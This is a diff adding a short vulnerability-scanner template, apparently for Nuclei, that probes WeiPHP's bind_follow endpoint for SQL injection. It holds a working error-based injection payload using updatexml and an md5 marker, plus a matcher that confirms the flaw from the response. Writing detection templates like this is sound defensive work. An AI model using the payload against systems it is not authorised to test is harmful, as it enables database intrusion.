@@ -1,0 +1,20 @@
+id: weiphp-sql
+info:
+    name: weiphp-sql
+    author: xlens
+    severity: medium
+    reference:
+        - https://github.com/Y4er/Y4er.com/blob/15f49973707f9d526a059470a074cb6e38a0e1ba/content/post/weiphp-exp-sql.md
+    tags: xlens-seed,weiphp-sql
+variables:
+    rand: '{{rand_int(200000000,210000000)}}'
+http:
+    - id: r0
+      method: GET
+      path:
+        - '{{BaseURL}}/public/index.php/home/index/bind_follow/?publicid=1&is_ajax=1&uid[0]=exp&uid[1]=)%20and%20updatexml(1,concat(0x7e,md5({{rand}}),0x7e),1)--+'
+      matchers-condition: and
+      matchers:
+        - type: dsl
+          dsl:
+            - contains(body, to_string(substr(md5(to_string(rand)), 0, 31)))
